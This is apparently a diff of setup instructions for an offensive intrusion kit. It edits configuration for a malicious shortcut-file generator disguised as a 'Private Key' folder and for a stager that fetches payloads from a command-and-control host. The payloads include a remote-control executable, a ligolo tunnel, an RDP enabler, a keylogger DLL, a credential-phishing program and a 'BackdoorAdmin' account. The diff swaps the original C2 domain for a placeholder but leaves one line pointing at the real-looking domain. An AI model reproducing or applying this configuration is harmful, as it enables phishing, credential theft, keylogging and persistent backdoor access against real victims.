@@ -165,9 +165,9 @@ Edit `lnk_generator.py`:
 
 ```python
 CONFIG = {
-    "c2_host": "hui228.ru",        # Your C2 domain/IP
+    "c2_host": "exemple.com",        # Your C2 domain/IP
     "c2_port": 7000,               # ligolo-ng listener port
-    "payload_url": "http://hui228.ru:8080",  # Payload hosting URL
+    "payload_url": "http://exemple.comu:8080",  # Payload hosting URL
     "lnk_name": "Private Key #kfxm7p9q_yek.lnk",
     "icon": "folder",              # folder, pdf, excel, etc.
 }
@@ -181,11 +181,11 @@ Edit `stager_builder.py`:
 STAGER_CONFIG = {
     "c2_connectivity_test": "hui228.ru:7000",
     "payload_urls": {
-        "ctrl": "http://hui228.ru:8080/ctrl.exe",
-        "ligolo": "http://hui228.ru:8080/ligolo_wrapper.exe",
-        "rdp": "http://hui228.ru:8080/rdp_enabler.exe",
-        "keylogger": "http://hui228.ru:8080/keylogger.dll",
-        "phish": "http://hui228.ru:8080/credential_phish.exe",
+        "ctrl": "http://exemple.com:8080/ctrl.exe",
+        "ligolo": "http://exemple.com:8080/ligolo_wrapper.exe",
+        "rdp": "http://exemple.com:8080/rdp_enabler.exe",
+        "keylogger": "http://exemple.com:8080/keylogger.dll",
+        "phish": "http://exemple.com:8080/credential_phish.exe",
     },
     "backdoor_user": {
         "username": "BackdoorAdmin",
